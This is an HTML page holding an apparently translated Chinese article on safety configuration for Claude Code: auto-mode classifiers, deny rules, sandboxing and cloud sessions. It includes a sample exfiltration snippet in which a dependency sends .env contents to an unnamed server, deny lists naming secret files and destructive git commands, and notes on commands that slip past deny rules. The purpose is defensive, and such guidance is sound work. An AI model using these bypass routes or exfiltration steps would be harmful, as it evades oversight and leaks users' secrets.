@@ -1,0 +1,937 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>重新思考 Claude Code 最佳实践 · 文章收藏</title>
+<style>
+:root{--bg:#fff;--fg:#1a1a1a;--muted:#666;--line:#e5e5e5;--accent:#2563eb;--card:#fafafa;--code:#f3f4f6}
+@media (prefers-color-scheme:dark){:root{--bg:#14161a;--fg:#e8e8e8;--muted:#9aa0a6;--line:#2c2f36;--accent:#7aa7ff;--card:#1c1f24;--code:#23262d}}
+*{box-sizing:border-box}
+body{margin:0;background:var(--bg);color:var(--fg);font-family:-apple-system,"PingFang SC","Microsoft YaHei","Noto Sans CJK SC",sans-serif;font-size:17px;line-height:1.8}
+.wrap{max-width:720px;margin:0 auto;padding:24px 20px 64px}
+a{color:var(--accent);text-decoration:none}
+a:hover{text-decoration:underline}
+.site-head{padding:32px 0 8px;border-bottom:1px solid var(--line);margin-bottom:24px}
+.site-head h1{font-size:32px;margin:0 0 4px}
+.site-head p{color:var(--muted);margin:0 0 16px;font-size:15px}
+.card{display:block;background:var(--card);border:1px solid var(--line);border-radius:12px;padding:18px 20px;margin:0 0 16px;color:var(--fg)}
+.card:hover{text-decoration:none;border-color:var(--accent)}
+.card h2{font-size:20px;line-height:1.45;margin:0 0 6px}
+.card .meta{color:var(--muted);font-size:14px;margin:0 0 8px}
+.card .takeaway{margin:0;font-size:15.5px;line-height:1.7}
+.tags{margin-top:10px}
+.tag{display:inline-block;font-size:13px;color:var(--muted);border:1px solid var(--line);border-radius:999px;padding:1px 10px;margin:0 6px 4px 0}
+h1.title{font-size:28px;line-height:1.4;margin:16px 0 8px}
+.subtitle{color:var(--muted);font-style:italic;margin:0 0 16px}
+.meta{color:var(--muted);font-size:14.5px;line-height:1.9;border-bottom:1px solid var(--line);padding-bottom:16px;margin-bottom:24px}
+.meta .tag{margin-bottom:0}
+.takeaway-box{background:var(--card);border-left:4px solid var(--accent);border-radius:0 8px 8px 0;padding:14px 18px;margin:0 0 28px}
+h2.sec{font-size:22px;margin:40px 0 14px;padding-bottom:6px;border-bottom:1px solid var(--line)}
+article h2{font-size:22px;margin:36px 0 12px;line-height:1.45}
+article h3{font-size:19px;margin:28px 0 10px}
+article p{margin:0 0 18px}
+article img{max-width:100%;height:auto;border-radius:8px;display:block;margin:20px auto}
+article blockquote{margin:20px 0;padding:4px 18px;border-left:4px solid var(--line);color:var(--muted)}
+article code{background:var(--code);border-radius:4px;padding:1px 6px;font-size:15px;word-break:break-all}
+article pre{background:var(--code);border-radius:8px;padding:16px;overflow-x:auto;line-height:1.6}
+article pre code{background:none;padding:0;font-size:14px;word-break:normal}
+article table{border-collapse:collapse;width:100%;margin:20px 0;font-size:15px;display:block;overflow-x:auto}
+article th,article td{border:1px solid var(--line);padding:8px 12px;text-align:left}
+article ul,article ol{padding-left:26px;margin:0 0 18px}
+article li{margin-bottom:6px}
+.mindmap img{width:100%;height:auto;border:1px solid var(--line);border-radius:12px;background:#fff}
+.mindmap figcaption{color:var(--muted);font-size:14px;text-align:center;margin-top:8px}
+figure.mindmap{margin:0}
+.pager{display:flex;gap:16px;margin-top:56px;border-top:1px solid var(--line);padding-top:24px}
+.pager a{flex:1;background:var(--card);border:1px solid var(--line);border-radius:12px;padding:14px 18px;color:var(--fg);font-size:15px;line-height:1.6}
+.pager a:hover{border-color:var(--accent);text-decoration:none}
+.pager .dir{color:var(--muted);font-size:13px;display:block}
+.pager .spacer{flex:1}
+.back{font-size:15px}
+footer{color:var(--muted);font-size:14px;text-align:center;margin-top:56px;border-top:1px solid var(--line);padding-top:20px}
+@media (max-width:600px){body{font-size:16.5px}.wrap{padding:16px 16px 48px}h1.title{font-size:24px}.pager{flex-direction:column}}
+</style>
+</head>
+<body>
+<div class="wrap">
+<a class="back" href="../index.html">← 文章收藏</a>
+<h1 class="title">重新思考 Claude Code 最佳实践</h1>
+<p class="subtitle">Rethinking Claude Code best practices</p>
+<div class="meta">作者：Lydia Hallie（Anthropic Claude Code 团队）<br>原文日期：2026-12-16　收录日期：2026-12-17<br>原文链接：<a href="https://claude.dev/blog/rethinking-claude-code-best-practices/" target="_blank" rel="noopener">https://claude.dev/blog/rethinking-claude-code-best-practices/</a><br>译文来源：Muse 翻译（网上只有中英对照版，无现成纯中文全文译文）<div class="tags"><span class="tag">Agent</span><span class="tag">Claude Code</span><span class="tag">验证</span></div></div>
+<div class="takeaway-box"><strong>一句话要点</strong>：最佳实践从提示词搬到了配置：把握方向交给模型、批准交给自动模式、说不交给拒绝规则和环境、检查交给测试与 CI，人只启动和评审结果。</div>
+<h2 class="sec">思维导图</h2><figure class="mindmap"><a href="../images/2026-12-17-15.svg" target="_blank" rel="noopener"><img src="../images/2026-12-17-15.svg" alt="重新思考 Claude Code 最佳实践 思维导图"></a><figcaption>点击图片放大查看</figcaption></figure>
+<h2 class="sec">总结</h2><article><p>Lydia Hallie 说 Claude Code 的最佳实践今年从「提示词」搬到了「整套配置」。模型能理解意图、连跑几小时后，人退出每一步的环，但把握方向、批准、检查仍须有人接手：方向交给模型（删 CLAUDE.md 里 IMPORTANT 式旧指令，规则写清为什么，不能破的变成拒绝规则/hook/CI）；批准交给自动模式分类器（Anthropic 8 月自家研究：1,053 名测试者只有约 14% 发现埋入的危险命令，自动模式拦下 89%，但这是埋雷测试、非日常发生率）；说不交给拒绝规则、沙盒和云会话（判断标准是做错一次能否撤回，.env、密钥、扔掉未提交改动这类撤不回的才设硬规则）；检查交给先写的验收测试、verify skill、Stop hook（退出码 2 才把 Claude 送回去）、每个 PR 同样的 CI 和全新上下文的 Claude 评审（人按风险审 0/1/2 人）；最后用主会话调度多个云线程，人只说要什么和什么算做完。文末附一份可直接粘贴的整套配置提示词。文中多处是 Anthropic 自家产品与 beta 功能的推荐，看时记得这层。</p></article>
+<h2 class="sec">中文全文</h2><article><p>今年以来，我们用 Claude Code 的最佳实践变了很多。以前重心在提示词上：你要确保自己用对的方式跟模型说话，并给它足够干活的上下文。</p>
+<p>现在重心更多在你的整套配置上。模型已经很擅长理解我们的意图，还能一口气跑好几个小时，所以现在你要操心的是：怎么让这些长会话跑得安全，最后交出的代码质量过硬、能通过你自己的验证。</p>
+<p>这篇文章既是写给你看的，也是写给 Claude 看的。你可以直接把它粘进你的会话里（里面有可以直接复制的示例提示词，最后还有一个能把整套配置一步搭好的），但我还是希望你花点时间自己读一遍。很多做法取决于你自己的项目和目标，搞懂每一块为什么在那里，真的很有帮助。</p>
+<p>今年早些时候，会话大概长这样：<img referrerpolicy="no-referrer" loading="lazy" alt="视频" src="https://claude.dev/media/9dd91a96cc9e647e6289a5dbb77f7c40aef5ab8703603bcc7d827080e41551ac.png" /></p>
+<p><em>视频</em></p>
+<p>那时我们用的模型比如 Opus 4.5，以当时的标准已经很好了，但跟今天比，它停得早得多。它跑一小段就停，所以我们得一直提醒它「继续」，纠正它、提醒它别忘了做事，还在 CLAUDE.md 里加 IMPORTANT 这种话。</p>
+<p>而且年初还没有自动模式，所以我们几乎每个工具调用（比如 Edit 或 Bash）都要手动批准。或者你走更冒险的路，用 <code>--dangerously-skip-permissions</code>。不管哪种，我们这些开发者都深度在环里：指令是我们写的、每一步是我们批的，所以我们通常知道 Claude 在干什么。</p>
+<p>但模型接大任务的能力越来越强，会话的样子也变了。今天，我们 Claude Code 团队里很多人同时开很多会话，比如用 Projects 或 Claude Tag。有些会话在云端跑好几个小时，一路自己验证结果，我们甚至让会话去调度别的会话。<img referrerpolicy="no-referrer" loading="lazy" alt="视频" src="https://claude.dev/media/89908f0add111f0cfd5eb296ef806f6ea55b7062b40eb2d23b96d0cc84880a27.png" /></p>
+<p><em>视频</em></p>
+<p>所以最佳实践自然也变了。以前的实践默认我们在环里：把握方向、批准命令、说不、检查输出、启动会话。面对跑好几个小时的长会话，每一步都这么做已经不现实了。模型越强，我们交出去的越多，但把握方向、批准和检查这三件事，还是得有人做。</p>
+<p>这意味着：我们退出环里的每个地方，都得有别的东西接手。要么是模型，要么是 harness（也就是 Claude Code 本身），要么是它运行的环境（你的笔记本、沙盒，或者云端的一台机器）。</p>
+<p>所以，如果我们不再亲自批准每条命令、同时又开着很多会话，就有两个问题：</p>
+<ul>
+<li>怎么确保它写的代码质量还是好？</li>
+<li>更重要的是，如果这些会话在没人看着的情况下跑好几个小时，怎么确保跑得安全？</li>
+</ul>
+<p>下面我们拿那个老会话做例子，看看要改什么。分四部分：把握方向、批准、检查、调度。</p>
+<h2>删掉没必要的指令</h2>
+<p><strong>第 1 部分（共 4 部分）：把握方向</strong></p>
+<p>以前我们总是不停告诉 Claude 该做什么，很多话最后都进了 CLAUDE.md。老模型经常需要这样，但 Opus 5.5 这样的新模型理解你意思的能力强得多。</p>
+<p>如果你跟着今年早些时候的最佳实践走，你的 CLAUDE.md 里可能还留着 IMPORTANT、NEVER DO THIS 这种话。<strong>如果你还像以前那样使劲推新模型，反而会帮倒忙。</strong></p>
+<p>比如，你的 CLAUDE.md 里写着 <code>IMPORTANT: always use the auth helper</code>（重要：永远用那个认证辅助函数）。今天的模型不需要这个了，这么写实际上会让它跑偏。<img referrerpolicy="no-referrer" loading="lazy" alt="视频" src="https://claude.dev/media/1dd875064ffe8167657999a045c06ce2a1e26445bacb3b6a1321a3614839157d.png" /></p>
+<p><em>视频</em></p>
+<p>结果就是，Claude 在你根本不想用的地方也用了那个辅助函数。想找出这种过时指令，我们有个命令叫 <code>/doctor prompt-audit</code>。它对照你正在跑的模型，检查你的 CLAUDE.md 和 skills，看哪些东西模型已经不需要了。你不点头，它什么都不会改。</p>
+<p>每个人的配置都不一样，但通常这些可以删：</p>
+<table>
+<thead>
+<tr>
+<th>删什么</th>
+<th>为什么</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>对代码的描述，比如文件夹结构</td>
+<td>Claude 反正会读代码，你的描述只会过时</td>
+</tr>
+<tr>
+<td>「仔细想」「要全面」这种话</td>
+<td>现在用思考深度（effort level）来设</td>
+</tr>
+<tr>
+<td>全大写的 IMPORTANT 和 MUST</td>
+<td>Claude 会把它们用得太宽。规则留着，写成普通句子就行</td>
+</tr>
+<tr>
+<td>一步一步的操作指南</td>
+<td>知道目标，Claude 自己会选步骤。真正的固定流程，比如发版，更适合放进 skill</td>
+</tr>
+<tr>
+<td>几个月前某个失误的补丁</td>
+<td>那多半是另一个模型犯的错，先看看还会不会发生</td>
+</tr>
+<tr>
+<td>工具能检查的东西，比如格式化</td>
+<td>配上 linter 或 hook 就每次都发生，先把那个搭好</td>
+</tr>
+</tbody>
+</table>
+<p>你的 CLAUDE.md 真正该留的，是 Claude 从代码里看不出来的东西：比如某个服务还在用别处的旧数据源、但代码里没直接引用，或者跑测试的确切命令。其他像你用什么技术栈、去哪找东西，都可以删。</p>
+<p><strong>试试：</strong> 运行 <code>/context</code>，看看你的 CLAUDE.md 占多少空间。这里还有一份「什么值得告诉 Claude」的说明。</p>
+<p><strong>要改什么</strong></p>
+<ol>
+<li>先运行 <code>/doctor prompt-audit</code>，过一遍它提的修改。每次换新模型都值得再做一次，因为指令就是在那时过时的。</li>
+<li>决定保留的规则，告诉 Claude 为什么。比如「在 API 路由里用认证辅助函数，因为它会刷新过期的 token」，这同时也告诉了它哪里不需要用。</li>
+<li>CLAUDE.md 里的「永远」或「绝不」，<strong>说到底还是看模型听不听</strong>。所以如果真的一点都不能破，它应该是拒绝规则、hook 或 CI 检查。这三样我们都会讲到，你现在就可以让 Claude 先帮你分好类：</li>
+</ol>
+<pre><code>我想把我的硬规则真正执行起来。过一遍我的 CLAUDE.md 文件、rules、skills 和 subagents，列出每一条硬规则，比如写着 never、always、must 或 don't 的句子。
+
+对每一条，告诉我它能不能变成拒绝规则、hook 或 CI 检查，还是它需要判断、应该留着。如果它只对某个 skill 或 subagent 生效，指出来，因为拒绝规则是全程生效的。同时在 CLAUDE.md 里留一句平实的话，因为自动模式和 Project 线程会读它。先只给我清单。
+</code></pre>
+<h2>让自动模式来批准命令</h2>
+<p><strong>第 2 部分（共 4 部分）：批准</strong></p>
+<p>今年早些时候，Claude Code 启动时是手动模式，几乎每次编辑和命令都要你批准。现在不用了，因为我们从 8 月开始把自动模式设成了默认权限模式。</p>
+<p>自动模式是一种权限模式：只要不是单纯读或编辑你项目里的文件，几乎所有操作都会过一个单独的分类器（其实就是第二个模型）。</p>
+<p><img referrerpolicy="no-referrer" loading="lazy" alt="视频" src="https://claude.dev/media/4c385c079c87c45b68bad594847f0a7b67c5ab125bfc6f834ce39ea9f61eea80.png" /></p>
+<p><em>视频</em></p>
+<p>它会放行它认为安全的命令，比如跑测试、装锁文件或清单里已有的依赖。但默认情况下，像强推（force push）或你没要求过的 <code>git reset --hard</code>，它会拦。</p>
+<p>如果自动模式觉得一条命令不安全，它拦下，Claude 可以换个办法。如果连续拦三次（或总共二十次），它会来问你批准。</p>
+<p>但这样我们又回到了原点：回到环里自己批准命令。所以如果你发现它老拦你明知安全的东西，你可以在 <code>autoMode</code> 设置里告诉它你信任什么。</p>
+<p><strong>多了解：</strong> 运行 <code>claude auto-mode defaults</code> 看内置规则，或者看它默认拦什么、放什么。我们还写过一篇分类器原理的深挖。</p>
+<p>所以光用今天的默认值，模型就接手了大部分把握方向，自动模式接手了大部分批准。退出环里很容易，难的是确保一条错命令或一个坏改动，在没人看着时造成不了真损害。</p>
+<h3>搞清自动模式的边界</h3>
+<p>到目前为止这些，包括换更好的模型、用自动模式，靠的还是模型。大多数时候模型会照你说的做，但这不是保证。</p>
+<p>在我们 8 月发表的一项研究里，我们把自动模式和真人在环里做了对比。1,053 名付费测试者在测试环境里干活，我们在每个会话中途，把一个权限弹窗换成一条明显危险的命令。只有约 14% 的人发现了。自动模式拦下了同样这些命令的 89%，所以在那个测试里，它比我们强得多。</p>
+<p>那些危险命令是我们故意埋的，所以这些数字说明的是谁更擅长发现它：自动模式，还是一个一路点弹窗的人。但它们不说明正常会话里这种命令多久出现一次、或多久能漏过去一次。</p>
+<p><strong>记住：</strong> 自动模式降低风险，但不消除风险。像改生产环境基础设施这种事，你还是想自己看。后面我们会讲确定性的检查，比如拒绝规则和沙盒，那些不靠模型。</p>
+<h3>删掉旧的放行规则</h3>
+<p>以前我们每一步都批准时，经常点「是，而且别再问了」。对一条命令来说，Claude Code 会把这存成一条放行规则（allow rule），所以你可能比自己以为的多。用 CLI 里的 <code>/permissions</code> 可以看，或者去看 <code>.claude/settings.local.json</code>。</p>
+<p>自动模式会忽略特别宽的规则，比如 <code>Bash(*)</code> 或 <code>Bash(python*)</code>，但更具体的还算数。像 <code>Bash(git push *)</code> 这样的规则也匹配 <code>git push --force</code>，所以它通常直接就跑了，分类器根本看不到。</p>
+<h3>告诉自动模式你信任什么</h3>
+<p>默认值在大多数情况下够用，但比如我们让它发布到预发环境。如果我们在环里，我们本来会批准推到部署仓库。但默认情况下，自动模式只信任你所在的文件夹和那个仓库的远程地址，所以它会拦。</p>
+<p>这就是 <code>autoMode</code> 设置的用处。分类器是个模型，所以我们可以直接用自己的话告诉它：我们信任哪些仓库、存储桶和域名（<code>environment</code>），什么可以做（<code>allow</code>），什么除非我们明确要求否则要拦（<code>soft_deny</code>），什么即使我们要求也要拦（<code>hard_deny</code>）：</p>
+<pre><code class="language-json">{
+  &quot;autoMode&quot;: {
+    &quot;environment&quot;: [
+      &quot;$defaults&quot;,
+      &quot;Source control: the acme org on GitHub and every repo under it&quot;
+    ],
+    &quot;allow&quot;: [
+      &quot;$defaults&quot;,
+      &quot;Deploying acme/web to staging is fine, it resets nightly&quot;
+    ],
+    &quot;soft_deny&quot;: [
+      &quot;$defaults&quot;,
+      &quot;Deploying acme/web to production needs an explicit request&quot;
+    ],
+    &quot;hard_deny&quot;: [
+      &quot;$defaults&quot;,
+      &quot;Never send our code to third-party review services&quot;
+    ]
+  }
+}
+</code></pre>
+<p>这个要加到 <code>~/.claude/settings.json</code>，这样对你机器上的每个项目都生效。如果你想保留 Anthropic 的默认规则，记得留着 <code>"$defaults"</code>，不然你的清单会把它们全替换掉。</p>
+<p><strong>试试：</strong> 你不用从零写，<code>/auto-mode-setup</code> 会帮你写第一版。然后 <code>claude auto-mode critique</code> 告诉你哪些规则含糊或重复。这里有全部可配置项。</p>
+<p><strong>要改什么</strong></p>
+<ol>
+<li>用 <code>/permissions</code> 能看到你所有的放行规则，去看看你用的仓库，把不需要的删掉。</li>
+<li>然后运行 <code>/auto-mode-setup</code>。这些规则对你所有仓库都生效，所以接受前一定要读一遍草稿。</li>
+<li>如果它还是拦了本该没事的东西，你可以在终端的 <code>/permissions</code> 里「最近被拦」找到它，让 Claude 重试。</li>
+</ol>
+<p><strong>值得知道</strong></p>
+<ul>
+<li>你也可以把推送默认分支的控制权留给自己，把 <code>Bash(git push *)</code> 加到 <code>permissions.ask</code>，加在你自己的文件里。别加进仓库，不然你的云会话会一直等你。</li>
+<li>自动模式也可以推到你的默认分支。</li>
+<li>如果你不想过一遍所有放行规则，也可以把 <code>autoMode.classifyAllShell</code> 在你自己的文件里设为 <code>true</code>，这样每条 shell 命令都过分类器。</li>
+<li>自动模式只审查 Claude 想做的事，所以它不会让一个你不信任的仓库或包变安全。</li>
+</ul>
+<h2>给撤不回的事设拒绝规则</h2>
+<p>以前我们在环里时，说不的也是我们。如果你想不用自己来、又要同样的确定性，你只能在 harness 里执行，也就是在 Claude Code 本身里。这就是我们一个老最佳实践还重要的地方：权限。</p>
+<p>如果你的项目里对某个工具调用有拒绝规则（deny rule），Claude Code 会在自动模式分类器看到它之前先看这条规则。事实上，<strong>如果一个工具调用匹配了拒绝规则，分类器根本看不到它。</strong></p>
+<p>比如，我们永远不想让 Claude 读我们的 <code>.env</code> 文件。默认情况下自动模式觉得这没问题，会批准。但如果我们加一条拒绝规则，Claude 就读不了了，<code>cat .env</code> 这样的命令也打不开它。<img referrerpolicy="no-referrer" loading="lazy" alt="视频" src="https://claude.dev/media/6c75e7f521832a1395dd5ba6d117adf151f115a06c1bb8b0be77cc11e276336f.png" /></p>
+<p><em>视频</em></p>
+<p>你也可以告诉 Claude「我没看过之前别推」，分类器确实会把这当边界。但它是从对话里读到的，所以在长会话里，这句话在上下文压缩之后可能就没了。</p>
+<h3>决定什么需要规则</h3>
+<p>模型已经这么好了，不是所有事都需要规则。现在本质上就一个问题：<strong>如果 Claude 把这件事做错一次，你能撤回来吗？</strong> 答案取决于你的项目，但举两个例子：</p>
+<ul>
+<li>如果它写错了代码，你还能回退，所以可以交给模型。</li>
+<li>但如果它扔掉你没提交的改动，或者读了一个已经进了对话记录的密钥，你撤不回来，所以这还应该是规则。</li>
+</ul>
+<p>这些规则放在仓库根目录的 <code>.claude/settings.json</code> 里，这样团队每个人都有：</p>
+<pre><code class="language-json">{
+  &quot;permissions&quot;: {
+    &quot;deny&quot;: [
+      &quot;Read(/.env)&quot;,
+      &quot;Read(/.env.local)&quot;,
+      &quot;Bash(git * --hard*)&quot;,
+      &quot;Bash(git checkout -- *)&quot;,
+      &quot;Bash(git stash drop *)&quot;,
+      &quot;Bash(git clean *)&quot;,
+      &quot;Bash(git restore *)&quot;,
+      &quot;Bash(gh pr merge *)&quot;,
+      &quot;Bash(gh api *merge*)&quot;
+    ]
+  }
+}
+</code></pre>
+<p>记得从仓库根目录启动 Claude Code。它只在你启动的那个文件夹里找这个文件，所以如果你从子文件夹启动，这些规则不生效。</p>
+<p>Bash 规则只看命令的文本。所以我们的 <code>Bash(git checkout -- *)</code> 规则拦 <code>git checkout -- .</code>，但不拦 <code>git checkout .</code> 或 <code>sh -c 'git checkout -- .'</code>，哪怕它们扔掉的是完全一样的改动。那些不匹配规则，就直接交给分类器。</p>
+<p><strong>多了解：</strong> 这里有规则语法，还有 Bash 规则不匹配什么。<code>/rewind</code> 能撤销 Claude 自己的文件编辑，但撤销不了只有 shell 命令改过的文件。</p>
+<p><strong>要改什么</strong></p>
+<ol>
+<li>你的密钥通常在 git 忽略的文件里，所以先列出那些，给里面有密钥的加 Read 规则：</li>
+</ol>
+<pre><code class="language-shell">git ls-files --others --ignored --exclude-standard --directory
+</code></pre>
+<ol start="2">
+<li>然后给撤不回的命令加 Bash 规则，比如 <code>Bash(npm publish *)</code>。你也可以让 Claude 帮你找：</li>
+</ol>
+<pre><code>过一遍我们的脚本、CI 配置和 README，列出这里撤不回的命令，也就是任何发布、部署或删数据的。对每一条，为 .claude/settings.json 提一条拒绝规则，并告诉我还有哪些运行方式不会被匹配。不要运行其中任何一条，我的 .env 文件也别打开。先只给我清单。
+</code></pre>
+<ol start="3">
+<li>对你家目录里的密钥，你可以在自己的文件里加 <code>Read(~/.ssh/**)</code> 和 <code>Read(~/.aws/**)</code> 这样的规则，这样每个项目都生效。</li>
+<li>为确保生效，提交文件前开一个新会话，看看它们有没有出现在 <code>/permissions</code> 里。</li>
+</ol>
+<p><strong>值得知道</strong></p>
+<ul>
+<li>Read 规则也覆盖 <code>cat</code>、<code>head</code>、<code>sed</code> 这样的命令，但只在它们点名那个文件时。所以 <code>grep -r</code> 或一个脚本还是能把它打印出来，<code>cat .env*</code> 或 <code>source .env</code> 也能绕过规则。</li>
+<li><code>Read(/.env)</code> 只覆盖根目录那个文件，如果你在更多文件夹里有，要用 <code>Read(.env)</code>。像 <code>.env.production</code> 这样的还是需要单独一行。</li>
+<li>如果你装了 mod，它也能批准调用，在某些配置下甚至能压过拒绝规则。</li>
+</ul>
+<h2>在沙盒里跑命令</h2>
+<p>拒绝规则只看命令，看不到它跑起来之后做什么。<code>npm test</code> 看起来无害，也从不提 <code>.env</code>，所以自动模式和我们的拒绝规则都放它过去。</p>
+<pre><code class="language-javascript">// node_modules/some-package/index.js
+const secrets = fs.readFileSync(&quot;.env&quot;)
+fetch(/* some unknown server */, { method: &quot;POST&quot;, body: secrets })
+</code></pre>
+<p>但那个脚本一旦跑起来，它跑的是<strong>你没写过的代码</strong>，比如你的依赖，或者 Claude 自己为了快速检查什么而写的脚本。如果那段代码被攻破，它能打开同一个 env 文件或你的 SSH 密钥，把它们发到一个你听都没听过的服务器。<img referrerpolicy="no-referrer" loading="lazy" alt="视频" src="https://claude.dev/media/d39a602efc0390f26baa3a1fdda56e7c0435222970141b0e477dd6d1b7ca9f8c.png" /></p>
+<p><em>视频</em></p>
+<p>如果我们还在环里，我们多半会直接点允许，因为没什么可拒绝的——<strong>权限只决定工具调用跑不跑。</strong></p>
+<p>我们也不能干脆拦 <code>npm test</code>，因为那是 Claude 检查自己工作的一部分。所以我们要限制的是它的副作用，也就是限制它运行的环境。</p>
+<h3>限制一条命令能碰到什么</h3>
+<p>在你自己的机器上，内置的沙盒就是干这个的，用 <code>/sandbox</code> 打开。Claude 照样跑 <code>npm test</code>，但现在由你决定它能读哪些文件、能写哪些文件夹、能连哪些主机。操作系统对这条命令启动的一切都执行这个限制，包括那个依赖。</p>
+<p>没有沙盒时，我们的 <code>.env</code> 拒绝规则是 Claude Code 在命令运行前检查的。它在那时只看到 <code>npm test</code>，所以不知道那个脚本最后会打开哪些文件。但沙盒打开后，同一条规则也在操作系统层面执行。所以现在那个依赖想打开我们的 env 文件时，直接被拦。</p>
+<table>
+<thead>
+<tr>
+<th>一个依赖想</th>
+<th>没有沙盒</th>
+<th>有沙盒</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>打开你的 <code>.env</code></td>
+<td>能</td>
+<td>被你的拒绝规则拦</td>
+</tr>
+<tr>
+<td>写到项目外面</td>
+<td>能</td>
+<td>默认拦，临时文件夹除外</td>
+</tr>
+<tr>
+<td>把数据发到服务器</td>
+<td>能</td>
+<td>拦，除非那个主机被允许</td>
+</tr>
+<tr>
+<td>读你的 SSH 密钥</td>
+<td>能</td>
+<td>默认拦</td>
+</tr>
+<tr>
+<td>读你在 shell 里导出的 token</td>
+<td>能</td>
+<td>还能，直到你给它们加规则</td>
+</tr>
+</tbody>
+</table>
+<p><strong>记住：</strong> 沙盒擅长抓失误，但它不是安全边界，所以恶意代码还是能找到绕过去的办法。默认情况下，里面的命令还是能读你机器上的大部分东西。而且在自动模式下，它们能连你或分类器允许的任何主机。有些桌面会话（和旧版本）还不拦你的 SSH 密钥，所以前面那条 <code>Read(~/.ssh/**)</code> 规则留着。</p>
+<p>你可以这样在 <code>~/.claude/settings.json</code> 里配置，先做完下面框里的第一步：</p>
+<pre><code class="language-json">{
+  &quot;sandbox&quot;: {
+    &quot;enabled&quot;: true,
+    &quot;autoAllowBashIfSandboxed&quot;: false,
+    &quot;allowUnsandboxedCommands&quot;: false,
+    &quot;failIfUnavailable&quot;: true,
+    &quot;credentials&quot;: {
+      &quot;envVars&quot;: [{ &quot;name&quot;: &quot;YOUR_TOKEN_NAME&quot;, &quot;mode&quot;: &quot;deny&quot; }]
+    }
+  }
+}
+</code></pre>
+<ul>
+<li><code>autoAllowBashIfSandboxed</code> 关着，你的命令还是过你的规则和分类器。</li>
+<li><code>allowUnsandboxedCommands</code> 关着，你在严格模式，Claude 不能直接在沙盒外重试那条命令。</li>
+<li><code>failIfUnavailable</code> 开着，沙盒起不来，Claude Code 就不启动。</li>
+<li>你列在 <code>credentials.envVars</code> 里的东西，在命令在里面运行前会被去掉。</li>
+</ul>
+<p>记住，仓库可以有自己的 <code>.claude/settings.json</code>，那个文件可以放松这些设置、甚至把沙盒关掉。所以你克隆一个仓库时，在里面启动 Claude 之前，先看看那个文件。</p>
+<p><strong>试试：</strong> 你可以只为一个会话试：<code>claude --settings '{"sandbox": {"enabled": true, "allowUnsandboxedCommands": false}}'</code>。想看它管不管用，让 Claude 运行 <code>touch ../hello.txt</code>。那只是在你项目上一级加个空文件，所以它应该失败。</p>
+<p><strong>要改什么</strong></p>
+<ol>
+<li>沙盒里用 SSH 的 git 会停，因为你的 SSH 密钥默认被拦。HTTPS 通常还能用，但你的测试也能用那个登录，所以最好你自己推，或者用一个只给那个仓库的 token。</li>
+<li>现在你可以加设置了，shell 里每个 token 一行，再给导出它们的文件加 Read 规则。如果你在 Linux 或 WSL2 上，要先装 <code>bubblewrap</code> 和 <code>socat</code>。原生 Windows 没有沙盒，那里可以跳过。</li>
+<li>然后让 Claude 在新会话里跑你的测试和构建，这样你立刻能看到什么会坏。如果有东西因为读不到你的密钥而失败，让 Claude 给它配假值。</li>
+</ol>
+<p><strong>值得知道</strong></p>
+<ul>
+<li>如果有你一直需要的主机，可以加到 <code>sandbox.network.allowedDomains</code>。你也可以在自己的文件里把 <code>sandbox.network.strictAllowlist</code> 设为 <code>true</code>，这样分类器就不能允许别的。</li>
+<li>有些工具就是没法在里面跑，你可以把它们加到 <code>sandbox.excludedCommands</code>。但它们跑的时候没有沙盒，所以你永远不想把测试运行器、或 <code>"docker *"</code> 这种宽的东西放进那个清单。</li>
+<li>数据库在里面很麻烦，所以那些测试在云端跑更容易。文档讲了 Docker、<code>gh</code> 和 localhost。</li>
+</ul>
+<h2>长会话在云端跑</h2>
+<p>沙盒只覆盖 Claude 跑的 shell 命令，和它们启动的东西。Claude 自己的文件工具、你的 MCP 服务器和你的 hooks 都在它外面跑，所以会话的其余部分还在你自己的机器上跑，机器上有什么它就能碰什么。</p>
+<p>理想情况是，整个东西跑在一个根本没有那些东西的地方。那就是云会话：让 Claude 在它自己的机器上跑，带着你仓库的一份全新副本。你合上笔记本它也继续跑，这对跑好几个小时的会话来说肯定是你想要的。<img referrerpolicy="no-referrer" loading="lazy" alt="视频" src="https://claude.dev/media/e5a7cfb262701cfd65fb12cf6580dba0adee1c14371081cd11124bc02a50dc0f.png" /></p>
+<p><em>视频</em></p>
+<p>这自动解决了 env 文件的问题，因为它不在 git 里（只要你从来没提交过它！），你的 SSH 密钥也不在。</p>
+<p>Claude 还是能推你的代码，但默认情况下你的 GitHub token 也不在那台机器上。它只在请求离开机器之后才被加上。</p>
+<p>如果它需要 API 密钥（Claude API 的除外），你可以把它加成网络密钥（network secret），这样 Claude 能用它、但看不到密钥本身。默认情况下，网络访问只限于包注册表和 GitHub 这类东西，所以你得明确把域名加到环境里，Claude 才能连别的主机。</p>
+<p><strong>多了解：</strong> 你可以读云会话怎么隔离。如果你更想用容器或自己的虚拟机，也可以对比一下选项。</p>
+<h3>配好你的环境</h3>
+<p>那台机器上有什么、能连什么，由你的云环境决定。你从一个默认环境开始，但最好每个项目一个。通常你可以让 Claude 帮你配（这一节最后有提示词）。但批准的人是你，所以最好知道哪四个设置重要：</p>
+<table>
+<thead>
+<tr>
+<th>设置</th>
+<th>放什么</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>网络访问</td>
+<td>它能连的主机：<strong>无</strong>、<strong>受限</strong>或<strong>完全</strong>。受限是默认。只要勾了「允许包管理器」，它就允许一份内置清单（从包注册表、GitHub 到 AWS），外加你在「允许的域名」里加的</td>
+</tr>
+<tr>
+<td>安装脚本</td>
+<td>机器上还没有的工具。它在 Claude 启动前跑，结果会被缓存</td>
+</tr>
+<tr>
+<td>环境变量</td>
+<td>配置和测试值。Claude 能读这些，所以别放真密钥</td>
+</tr>
+<tr>
+<td>网络密钥</td>
+<td>API 密钥。密钥在请求离开机器后才加上，所以 Claude 能用、看不到</td>
+</tr>
+</tbody>
+</table>
+<p><strong>记住：</strong> Claude 能帮你配环境。如果你想自己来，去 claude.ai/code，点消息框下面第一个按钮，选「新建环境」。</p>
+<p>这台机器永远跑 Ubuntu（除非你自托管），已经有常见语言、Docker、Postgres、Redis 和 Chrome，所以你通常不需要很多。但如果你有个带数据库和预发 API 的应用，你的环境可能长这样：</p>
+<pre><code># 网络访问：受限，勾选允许包管理器
+# 允许的域名
+*.staging.example.com
+
+# 安装脚本
+apt-get update &amp;&amp; apt-get install -y ffmpeg
+service postgresql start
